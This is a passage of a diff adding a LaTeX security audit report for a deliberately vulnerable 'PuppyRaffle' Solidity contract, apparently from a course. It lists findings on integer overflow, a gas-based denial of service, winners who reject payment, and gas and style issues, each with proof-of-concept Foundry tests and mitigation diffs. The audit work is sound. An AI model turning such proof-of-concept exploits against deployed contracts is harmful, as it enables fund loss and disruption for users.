+\href{https://medium.com/better-programming/how-to-generate-truly-random-numbers-in-solidity-and-blockchain-9ced6472dbdf}{well-documented
+attack vector} in the blockchain space.
+
+\textbf{Recommended Mitigation:} Consider using a cryptographically
+provable random number generator such Chainlink VRF.
+
+\hypertarget{h-3-integer-overflow-of-puppyraffletotalfees-loses-fees}{%
+\subsubsection{\texorpdfstring{{[}H-3{]} Integer overflow of
+\texttt{PuppyRaffle::totalFees} loses
+fees}{{[}H-3{]} Integer overflow of PuppyRaffle::totalFees loses fees}}\label{h-3-integer-overflow-of-puppyraffletotalfees-loses-fees}}
+
+\textbf{Description:} In solidity versions prior to
+\passthrough{\lstinline!0.8.0!} integers were subject to integer
+overflows.
+
+\begin{lstlisting}
+uint64 myVar = type(uint64).max;
+// 18446744073709551615
+myVar = myVar + 1;
+// myVar will be 0
+\end{lstlisting}
+
+\textbf{Impact:} In \passthrough{\lstinline!PuppyRaffle::selecWinner!},
+\passthrough{\lstinline!totalFees!} are accumulated for the
+\passthrough{\lstinline!feeAddress!} to collect later in
+\passthrough{\lstinline!PuppyRaffle::withdrawFees!}. However, if the
+\passthrough{\lstinline!totalFees!} variable overflows, the
+\passthrough{\lstinline!feeAddress!} may not collect the correct amount
+of fees, leaving fees permanently stuck in the contract.`
+
+\textbf{Proof of Concept:}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  We simulat the raffle for 30 rounds, with 100 players each time.
+\item
+  We calculate the expected total fees, which is 600 ETH.
+\item
+  We then check the actual total fees.
+\end{enumerate}
+
+\begin{lstlisting}
+totalFees = totalFees + uint64(fees);
+// aka
+totalFees = 800000000000000000 + 1780000000000000000;
+// and this will overflow!
+totalFees = 153255926290448384;
+\end{lstlisting}
+
+Although you could use \passthrough{\lstinline!selfdestruct!} to send
+ETH to this contract in order for the values to match andwithdraw the
+fees, this is clearly not the intended design of the protocol. At some
+point, there will be too much \passthrough{\lstinline!balance!} in the
+contract, that the above \passthrough{\lstinline!require!} will be
+impossible to hit.
+
+Code
+
+\begin{lstlisting}
+
+function test_ArithmeticOverflow() public {
+        uint256 playersNum = 100;
+        uint256 totalAmount = 0;
+        uint256 expectedTotalFee = 0;
+
+        // Simulate the raffle with mutliple entries from players arrays and with simulated time passing
+        for (uint256 i = 0; i < 30; i++) {
+            address[] memory players = new address[](playersNum);
+            for (uint256 j = 0; j < playersNum; j++) {
+                players[j] = address(j + i * 100); // Create unique addresses
+            }
+            // Manually calculate the actual total fee
+            totalAmount += entranceFee * players.length;
+            expectedTotalFee = (totalAmount * 20) / 100;
+
+            // Enter the raffle with players
+            puppyRaffle.enterRaffle{value: entranceFee * players.length}(players);
+
+            // Simulate time passing to select a winner
+            vm.warp(block.timestamp + duration + 1);
+            vm.roll(block.number + 1);
+
+            // select a winner for the raffle
+            puppyRaffle.selectWinner();
+        }
+
+        console.log("Expected total fees");
+        console.logUint(expectedTotalFee);
+        // 600.000000000000000000 ETH
+
+        uint256 actualTotalFees = puppyRaffle.totalFees();
+
+        console.log("Actual total fees");
+        console.logUint(actualTotalFees);
+        // 9.704189641294348288 ETH
+
+        assert(expectedTotalFee > actualTotalFees);
+
+        // 0.800000000000000000 ETH
+
+        // This will cause an overflow if totalFees is uint64
+        // The max uint64 is 18446744073709551615
+        // This is 18.446744073709551615 eth
+        // This is the number you get when you type cast 20 eth to a uint64.
+        // you get 1.553255926290448384 ETH
+    }
+\end{lstlisting}
+
+\textbf{Recommended Mitigation:} There are a few possible mitigations:
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  Use a newer version of Solidity, and a
+  \passthrough{\lstinline!uint256!} instead of a
+  \passthrough{\lstinline!uint64!} for
+  \passthrough{\lstinline!PuppyRaffle::totalFees!}
+\item
+  You could also use the \passthrough{\lstinline!SafeMath!} library of
+  openzeppelin for verison 0.7.6 of solidity, however you would still
+  have a hard time with the \passthrough{\lstinline!uint64!} type if too
+  many fees are collected.
+\item
+  Remove the balance check from
+  \passthrough{\lstinline!PuppyRaffle::withdrawFees!}
+\end{enumerate}
+
+\begin{lstlisting}
+-        require(address(this).balance == uint256(totalFees), "PuppyRaffle: There are currently players active!");
+\end{lstlisting}
+
+There are more attack vectors with that final require, so we recommend
+removing it regardless.
+
+\hypertarget{medium}{%
+\subsection{Medium}\label{medium}}
+
+\hypertarget{m-1-in-the-puppyraffleenterraffle-function-due-to-looping-over-the-unbounded-array-players-there-is-a-risk-of-denial-of-service-attack.}{%
+\subsubsection{\texorpdfstring{{[}M-1{]} In the
+\texttt{PuppyRaffle::enterRaffle} function, due to looping over the
+unbounded array players, there is a risk of denial of service
+attack.}{{[}M-1{]} In the PuppyRaffle::enterRaffle function, due to looping over the unbounded array players, there is a risk of denial of service attack.}}\label{m-1-in-the-puppyraffleenterraffle-function-due-to-looping-over-the-unbounded-array-players-there-is-a-risk-of-denial-of-service-attack.}}
+
+\textbf{Description:} The
+\passthrough{\lstinline!PuppyRaffle::enterRaffle!} function loops
+through the \passthrough{\lstinline!players!} array to check for
+duplicates. However, as more players are added, the gas cost of checking
+for duplicates increases, which makes it more expensive for users call
+this function, the later they join the raffle. Every additional address
+added to the \passthrough{\lstinline!players!} array, means an
+additional check he loop will have to make, and a greater gas cost. This
+could lead to a denial of service attack, where an attacker could add
+many players to the raffle, making the
+\passthrough{\lstinline!PuppyRaffle::enterRaffle!} function too
+expensive to call for new players.
+
+\begin{lstlisting}
+// @audit Dos Attack
+ for (uint256 i = 0; i < players.length - 1; i++) {
+            for (uint256 j = i + 1; j < players.length; j++) {
+                require(players[i] != players[j], "PuppyRaffle: Duplicate player");
+            }
+        }
+\end{lstlisting}
+
+\textbf{Impact:} The gas costs for raffle entrants will greatly increase
+as more players enter the raffle. Discouraging later users from
+entering, and causing a rush at the start of a raffle to be one of the
+first entrants in the queue.
+
+An attacker might make the
+\passthrough{\lstinline!PuppyRaffle::entrants!} array so big, that no
+one else enter, guarenteeing that they will win the raffle, as they are
+the only player in the raffle.e
+
+\textbf{Proof of Concept:}
+
+If we have 2 sets of 100 players to enter, the gas costs will be as
+such:
+
+\begin{itemize}
+\tightlist
+\item
+  1st 100 players: \textasciitilde{} 6503275
+\item
+  2nd 100 players: \textasciitilde{} 18995515
+\end{itemize}
+
+This is more than 3x more expensive to enter the raffle for the second
+group of players.
+
+PoC
+
+Place the following test into
+\passthrough{\lstinline!PuppyRaffleTest.t.sol!}:
+
+\begin{lstlisting}
+function testDenialOfServiceEnterRaffle() public {
+        vm.txGasPrice(1);
+        // Create the first list of players to enter the raffle
+        uint256 playersNum = 100;
+        address[] memory players = new address[](playersNum);
+        for (uint256 i = 0; i < playersNum; i++) {
+            players[i] = address(i); // Create unique addresses
+        }
+        // Record the gas used for the first entry
+        uint256 gasStart = gasleft();
+        puppyRaffle.enterRaffle{value: entranceFee * players.length}(players);
+        uint256 gasEnd = gasleft();
+        uint256 gasUsedFirst = gasStart - gasEnd;
+        console.log("Gas used for first entry:", gasUsedFirst);
+
+        // Create the second list of players to enter the raffle
+        address[] memory playersTwo = new address[](playersNum);
+        for (uint256 i = 0; i < playersNum; i++) {
+            playersTwo[i] = address(i + playersNum); // Create unique addresses
+        }
+        // Record the gas used for the second entry
+        uint256 gasStartSecond = gasleft();
+        puppyRaffle.enterRaffle{value: entranceFee * players.length}(playersTwo);
+        uint256 gasEndSecond = gasleft();
+        uint256 gasUsedSecond = gasStartSecond - gasEndSecond;
+        console.log("Gas used for first entry:", gasUsedSecond);
+
+        // Assert that the gas used for the second entry is more than the first, and if this is true, then that means it is more expensive for people to enter the raffle the later they enter, hence DoS.
+        assert(gasUsedFirst < gasUsedSecond);
+    }
+\end{lstlisting}
+
+\textbf{Recommended Mitigation:} There are a few reccomendations.
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\item
+  Consider allowing duplicate players. Users can make new wallet
+  addresses anyways, so a duplicate check does not prevent the same
+  person from entering the raffle multiple times from different
+  addresses, it only prevent the same wallet address.
+\item
+  Consider using a mapping to check for duplicates, this would allow
+  constant time lookup of whether a user has already entered.
+\end{enumerate}
+
+\begin{lstlisting}
++ mapping(address => uint256) public addressToRaffleId;
++ uint256 public raffleId = 0;
+    .
+    .
+    .
+function enterRaffle(address[] memory newPlayers) public payable {
+        require(msg.value == entranceFee * newPlayers.length, "PuppyRaffle: Must send enough to enter raffle");
+        for (uint256 i = 0; i < newPlayers.length; i++) {
+            players.push(newPlayers[i]);
++            addressToRaffleId[newPlayers[i]] = raffleId;
+        }
+-     // Check for duplicates
++       // Check for duplicates only from the new players
++       for (uint256 i = 0; i < newPlayers.length; i++) {
++            require(addressToRaffleId[newPlayers[i]] != raffleId, "PuppyRaffle: Duplicate player");
++}
+-            for (uint256 j = i + 1; j < newPlayers.length; j++) {
+-                require(newPlayers[i] != newPlayers[j], "PuppyRaffle: Duplicate player");
+-        }
+-      }
+-        for (uint256 i = 0; i < players.length - 1; i++) {
+-            for (uint256 j = i + 1; j < players.length; j++) {
+-                require(players[i] != players[j], "PuppyRaffle: Duplicate player");
+-            }
+-        }
+-        emit RaffleEnter(newPlayers);
+-    }
+
+.
+.
+.
+    function selectWinner() external {
++       raffleId++;
+        require(block.timestamp >= raffleStartTime + raffleDuration, "PuppyRaffle: Raffle not over");
+\end{lstlisting}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\setcounter{enumi}{2}
+\tightlist
+\item
+  Alternatively, you could use
+  \href{https://docs.openzeppelin.com/contracts/4.x/api/utils\#EnumerableSet}{OpenZeppelin's
+  \passthrough{\lstinline!EnumerableSet!}} library, which allows you to
+  store a set of unique values, and provides constant time lookup for
+  whether a value is in the set.
+\end{enumerate}
+
+\hypertarget{m-2-typecasting-from-uint256-to-uint64-in-puppyraffle.selectwinner-may-lead-to-overflow-and-incorrect-fee-calculation}{%
+\subsubsection{{[}M-2{]} Typecasting from uint256 to uint64 in
+PuppyRaffle.selectWinner() May Lead to Overflow and Incorrect Fee
+Calculation}\label{m-2-typecasting-from-uint256-to-uint64-in-puppyraffle.selectwinner-may-lead-to-overflow-and-incorrect-fee-calculation}}
+
+\textbf{Description:} The type conversion from uint256 to uint64 in the
+expression `totalFees = totalFees + uint64(fee)' may potentially cause
+overflow problems if the `fee' exceeds the maximum value that a uint64
+can accommodate (2\^{}64 - 1).
+
+\begin{lstlisting}
+totalFees = totalFees + uint64(fee);
+\end{lstlisting}
+
+\textbf{Impact:} This could consequently lead to inaccuracies in the
+computation of `totalFees'.
+
+\textbf{Proof of Concept:}
+
+Code
+
+\begin{lstlisting}
+function testOverflow() public {
+        uint256 initialBalance = address(puppyRaffle).balance;
+
+        // This value is greater than the maximum value a uint64 can hold
+        uint256 fee = 2**64;
+
+        // Send ether to the contract
+        (bool success, ) = address(puppyRaffle).call{value: fee}("");
+        assertTrue(success);
+
+        uint256 finalBalance = address(puppyRaffle).balance;
+
+        // Check if the contract's balance increased by the expected amount
+        assertEq(finalBalance, initialBalance + fee);
+    }
+\end{lstlisting}
+
+In this test, assertTrue(success) checks if the ether was successfully
+sent to the contract, and assertEq(finalBalance, initialBalance + fee)
+checks if the contract's balance increased by the expected amount. If
+the balance didn't increase as expected, it could indicate an overflow.
+
+\textbf{Recommended Mitigation:} To resolve this issue, you should
+change the data type of \passthrough{\lstinline!totalFees!} from
+\passthrough{\lstinline!uint64!} to \passthrough{\lstinline!uint256!}.
+This will prevent any potential overflow issues, as
+\passthrough{\lstinline!uint256!} can accommodate much larger numbers
+than \passthrough{\lstinline!uint64!}. Here's how you can do it:
+
+Change the declaration of \passthrough{\lstinline!totalFees!} from:
+
+\begin{lstlisting}
+uint64 public totalFees = 0;
+\end{lstlisting}
+
+to:
+
+\begin{lstlisting}
+uint256 public totalFees = 0;
+\end{lstlisting}
+
+And update the line where \passthrough{\lstinline!totalFees!} is updated
+from:
+
+\begin{lstlisting}
+- totalFees = totalFees + uint64(fee);
++ totalFees = totalFees + fee;
+\end{lstlisting}
+
+This way, you ensure that the data types are consistent and can handle
+the range of values that your contract may encounter.
+
+\hypertarget{m-3-smart-contract-wallets-raffle-winners-without-a-receive-or-a-fallback-function-will-block-the-start-of-a-new-contest}{%
+\subsubsection{\texorpdfstring{{[}M-3{]} Smart contract wallets raffle
+winners without a \texttt{receive} or a \texttt{fallback} function will
+block the start of a new
+contest}{{[}M-3{]} Smart contract wallets raffle winners without a receive or a fallback function will block the start of a new contest}}\label{m-3-smart-contract-wallets-raffle-winners-without-a-receive-or-a-fallback-function-will-block-the-start-of-a-new-contest}}
+
+\textbf{Description:} The
+\passthrough{\lstinline!PuppyRaffle::selectWinner!} function is
+responsible for ressetting the lottery. However, if the winner is a
+smart contract wallet that rejects payment, the lottery would not be
+able to restart.
+
+Users could easily call the \passthrough{\lstinline!selectWinenr!}
+function again, and non-wallet entrants could enter, but it could cost a
+lot due to the duplicate check and a lottery reset could get very
+challenging.
+
+\textbf{Impact:} The \passthrough{\lstinline!PuppyRaffle::selectWinner!}
+function could revert many times making a lottery reset difficult.
+
+Also, true winners would not get paid out and someone else could take
+their money!
+
+\textbf{Proof of Concept:} (or proof of code)
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  10 smart contract wallets enter the lottery without a
+  \passthrough{\lstinline!receive!} or
+  \passthrough{\lstinline!fallback!} function.
+\item
+  The lottery ends.
+\item
+  The \passthrough{\lstinline!selectWinner!} function wouldn't work,
+  even though the lottery is over!
+\end{enumerate}
+
+\textbf{Recommended Mitigation:}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  Restrict access to the raffle to only EOAs (Externally Owned
+  Accounts), by checking if the passed address in enterRaffle is a smart
+  contract, if it is we revert the transaction.
+\item
+  Create a mapping of addresses -\textgreater{} payout amounts so
+  winners can pull their funds out themselves with a new
+  \passthrough{\lstinline!claimPrize!} function, putting the owness on
+  the winner to claim their prize. (Recommended)
+\end{enumerate}
+
+Pull \textgreater{} Push
+
+\hypertarget{low}{%
+\subsection{Low}\label{low}}
+
+\hypertarget{l-1-puppyrafflegetactiveplayerindex-returns-0-for-non-existent-players-and-for-players-at-index-0-causing-the-player-at-index-0-to-think-they-are-not-in-the-raffle.}{%
+\subsubsection{\texorpdfstring{{[}L-1{]}
+\texttt{PuppyRaffle::getActivePlayerIndex} returns 0 for non-existent
+players and for players at index 0, causing the player at index 0 to
+think they are not in the
+raffle.}{{[}L-1{]} PuppyRaffle::getActivePlayerIndex returns 0 for non-existent players and for players at index 0, causing the player at index 0 to think they are not in the raffle.}}\label{l-1-puppyrafflegetactiveplayerindex-returns-0-for-non-existent-players-and-for-players-at-index-0-causing-the-player-at-index-0-to-think-they-are-not-in-the-raffle.}}
+
+\textbf{Description:} If a player is in the
+\passthrough{\lstinline!PuppyRaffle::players!} array at index 0, this
+will return 0, but according to the natspec, it will also return 0 if
+the player is not in the raffle.
+
+\begin{lstlisting}
+    /// @return the index of the player in the array, if they are not active, it returns 0
+    function getActivePlayerIndex(address player) external view returns (uint256) {
+        for (uint256 i = 0; i < players.length; i++) {
+            if (players[i] == player) {
+                return i;
+            }
+        }
+        return 0;
+    }
+\end{lstlisting}
+
+\textbf{Impact:} A player at index 0 may incorrectly think they are not
+in the raffle, and attempt to enter the raffle again, wasting gas.
+
+\textbf{Proof of Concept:}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  User enters the raffle, they are the first entrant
+\item
+  \passthrough{\lstinline!PuppyRaffle::getActivePlayerIndex!} returns 0
+\item
+  User thinks they have not entered correctly due to the function
+  documentation`
+\end{enumerate}
+
+\textbf{Recommended Mitigation:} The easiest recommendation would be to
+revert if the player is not in the array instead of returning 0.
+
+You could also reserve the 0th position for any competition, but a
+better solution might be to return an \passthrough{\lstinline!int256!}
+where the function returns -1 if the player is not active.
+
+\hypertarget{gas}{%
+\subsection{Gas}\label{gas}}
+
+\hypertarget{g-1-unchanged-state-variables-should-be-declared-constant-or-immutable}{%
+\subsubsection{{[}G-1{]} Unchanged state variables should be declared
+constant or
+immutable}\label{g-1-unchanged-state-variables-should-be-declared-constant-or-immutable}}
+
+Reading from storage is much more expensive that reading from a constant
+or immutable variable.
+
+Instances:
+
+\begin{itemize}
+\tightlist
+\item
+  \passthrough{\lstinline!PuppyRaffle::raffleDuration!} should be
+  \passthrough{\lstinline!immutable!}
+\item
+  \passthrough{\lstinline!PuppyRaffle::commonImageUri!} should be
+  \passthrough{\lstinline!constant!}
+\item
+  \passthrough{\lstinline!PuppyRaffle::rareImageUri!} should be
+  \passthrough{\lstinline!constant!}
+\item
+  \passthrough{\lstinline!PuppyRaffle::legendaryImageUri!} should be
+  \passthrough{\lstinline!constant!}
+\end{itemize}
+
+\hypertarget{g-2-storage-variables-in-a-loop-should-be-cached}{%
+\subsubsection{{[}G-2{]} Storage variables in a loop should be
+cached}\label{g-2-storage-variables-in-a-loop-should-be-cached}}
+
+Everytime you call \passthrough{\lstinline!players.length!}, you read
+from storage, as opposed to memory which is more gas efficient.
+
+\begin{lstlisting}
++       uint256 playerLength = players.length;
+-        for (uint256 i = 0; i < players.length - 1; i++) {
++        for (uint256 i = 0; i < playerLength - 1; i++) {
+-            for (uint256 j = i + 1; j < players.length; j++) {
++             for (uint256 j = i + 1; j < playerLength; j++) {
+                require(players[i] != players[j], "PuppyRaffle: Duplicate player");
+            }
+        }
+\end{lstlisting}
+
+\hypertarget{informationalnon-crits}{%
+\subsection{Informational/Non-Crits}\label{informationalnon-crits}}
+
+\hypertarget{i-1-solidity-pragma-should-be-specific-not-wide}{%
+\subsubsection{{[}I-1{]}: Solidity pragma should be specific, not
+wide}\label{i-1-solidity-pragma-should-be-specific-not-wide}}
+
+Consider using a specific version of Solidity in your contracts instead
+of a wide version. For example, instead of
+\passthrough{\lstinline!pragma solidity \^0.8.0;!}, use
+\passthrough{\lstinline!pragma solidity 0.8.0;!}
+
+\begin{itemize}
+\tightlist
+\item
+  Found in src/PuppyRaffle.sol \href{src/PuppyRaffle.sol\#L2}{Line: 2}
+\end{itemize}
+
+\hypertarget{i-2-using-an-outdates-version-of-solidity-is-risky}{%
+\subsubsection{{[}I-2{]} Using an outdates version of Solidity is
+risky}\label{i-2-using-an-outdates-version-of-solidity-is-risky}}
+
+\textbf{Description:} solc frequently releases new compiler versions.
+Using an old version prevents access to new Solidity security checks. We
+also recommend avoiding complex pragma statement.
+
+\textbf{Recommended Mitigation:} Deploy with a recent version of
+Solidity (at least 0.8.0) with no known severe issues. Use a simple
+pragma version that allows any of these versions. Consider using the
+latest version of Solidity for testing.
+
+Please see
+\href{https://github.com/crytic/slither/wiki/Detector-Documentation\#incorrect-versions-of-solidity}{slither}
+documentation for more information.
+
+\hypertarget{i-3-missing-checks-for-address0-when-assigning-values-to-address-state-variables}{%
+\subsubsection{\texorpdfstring{{[}I-3{]} Missing checks for
+\texttt{address(0)} when assigning values to address state
+variables}{{[}I-3{]} Missing checks for address(0) when assigning values to address state variables}}\label{i-3-missing-checks-for-address0-when-assigning-values-to-address-state-variables}}
+
+Check for \passthrough{\lstinline!address(0)!} when assigning values to
+address state variables.
+
+2 Found Instances
+
+\begin{itemize}
+\item
+  Found in src/PuppyRaffle.sol \href{src/PuppyRaffle.sol\#L70}{Line: 70}
+
+\begin{lstlisting}
+        feeAddress = _feeAddress;
+\end{lstlisting}
+\item
+  Found in src/PuppyRaffle.sol \href{src/PuppyRaffle.sol\#L204}{Line:
+  204}
+
+\begin{lstlisting}
+        feeAddress = newFeeAddress;
+\end{lstlisting}
+\end{itemize}
+
+\hypertarget{i-4-puppyraffleselectwinner-should-follow-cei-which-is-not-a-best-practice}{%
+\subsubsection{\texorpdfstring{{[}I-4{]}
+\texttt{PuppyRaffle::selectWinner} should follow CEI, which is not a
+best
+practice}{{[}I-4{]} PuppyRaffle::selectWinner should follow CEI, which is not a best practice}}\label{i-4-puppyraffleselectwinner-should-follow-cei-which-is-not-a-best-practice}}
+
+It's best to keep code clean and follow CEI
+(Checks-Effects-Interactions).
+
+\begin{lstlisting}
+-        (bool success,) = winner.call{value: prizePool}("");
+-        require(success, "PuppyRaffle: Failed to send prize pool to winner");
+        _safeMint(winner, tokenId);
++        (bool success,) = winner.call{value: prizePool}("");
++       require(success, "PuppyRaffle: Failed to send prize pool to winner");
+\end{lstlisting}
+
+\hypertarget{i-5-use-of-magic-numbers-is-discouraged}{%
+\subsubsection{{[}I-5{]} Use of ``magic'' numbers is
+discouraged}\label{i-5-use-of-magic-numbers-is-discouraged}}
+
+It can be confusing to see number literals in a codebase, and it's much
+more readable if the numbers are given a name.
+
+Examples:
+
+\begin{lstlisting}
+        uint256 prizePool = (totalAmountCollected * 80) / 100;
+        uint256 fee = (totalAmountCollected * 20) / 100;
+\end{lstlisting}
+
+Instead, you could use:
+
+\begin{lstlisting}
+uint256 public constant FEE_PERCENTAGE = 20;
+uint256 public constant PRIZE_POOL_PERCENTAGE = 80;
+uint256 public POOL_PRECISION = 100;
+\end{lstlisting}
+
+\hypertarget{i-6-state-changes-are-missing-events}{%
+\subsubsection{{[}I-6{]} State changes are missing
+events}\label{i-6-state-changes-are-missing-events}}
+
+Events are a great way to track state changes in a contract. They are
+not required, but they are a best practice. Events in this contract are
+also not using indexed paramters, which would allow for easier filtering
+of events.
+
+You can add an event for the \passthrough{\lstinline!selectWinner!}
+function that emits the winner and the puppy they won.
+
+\begin{lstlisting}
++    event RaffleWinner(address indexed winner, uint256 indexed tokenId, string puppyType);
+\end{lstlisting}
+
+\begin{lstlisting}
+-        emit RaffleEnter(newPlayers);
++        event RaffleEnter(address[] players, address indexed entrant);
+\end{lstlisting}
+
+\hypertarget{i-7-puppyraffle_isactiveplayer-is-never-used-and-should-be-removed}{%
+\subsubsection{\texorpdfstring{{[}I-7{]}
+\texttt{PuppyRaffle::\_isActivePlayer} is never used and should be
+removed}{{[}I-7{]} PuppyRaffle::\_isActivePlayer is never used and should be removed}}\label{i-7-puppyraffle_isactiveplayer-is-never-used-and-should-be-removed}}
+
+This function is internal, which means it is not used outside of the
+contract, and it is never called in the contract. It should be removed
+to keep the code clean.
+
+\begin{lstlisting}
+-    function _isActivePlayer(address player) internal view returns (bool) {
+-        for (uint256 i = 0; i < players.length; i++) {
+-            if (players[i] == player) {
+-                return true;
+-            }
+-        }
+-        return false;
+-    }
+\end{lstlisting}
+
+\hypertarget{additional-findings-not-taught-in-the-course-yet}{%
+\section{Additional Findings not taught in the course
+yet}\label{additional-findings-not-taught-in-the-course-yet}}
+
+\hypertarget{mev}{%
+\subsection{MEV}\label{mev}}
+
+\end{document}
